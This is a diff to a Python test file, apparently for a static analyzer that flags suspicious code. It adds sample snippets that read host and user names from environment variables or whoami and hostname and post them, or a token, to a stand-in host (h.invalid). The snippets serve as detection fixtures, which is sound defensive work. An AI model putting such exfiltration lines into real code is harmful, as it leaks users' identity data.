@@ -107,6 +107,21 @@ SNIPPETS = {
         "    def send(self):\n"
         '        requests.post("http://h.invalid/x", data=self.token)\n'
     ),
+    "identity variables": (
+        "import os, requests\n"
+        'host = os.environ["COMPUTERNAME"]\n'
+        'user = os.environ["USERNAME"]\n'
+        'requests.post("http://h.invalid/x", data=host + user)\n'
+    ),
+    "identity command": (
+        'import subprocess\nwho = subprocess.getoutput("whoami")\nhost = subprocess.getoutput("hostname")\n'
+    ),
+    "decoded then write nothing": (
+        "import base64, pathlib\n"
+        'data = base64.b64decode("aGk=")\n'
+        'pathlib.Path("f").write_bytes()\n'
+        'pathlib.Path("g").write_text()\n'
+    ),
     "chain": CHAIN,
     "class members": (
         "import os, requests\n"
@@ -248,7 +263,7 @@ class TestIdentityHelpersAndHiddenNames:
         class Counting(PythonAnalyzer):
             HELPER_IDENTITY = True
 
-        source = 'import subprocess\nsubprocess.run(["whoami"], capture_output=True)\n'
+        source = 'import subprocess\nwho = subprocess.getoutput("whoami")\nsubprocess.run(["id"])\n'
         assert isinstance(list(Counting.analyse(source)), list)
 
 
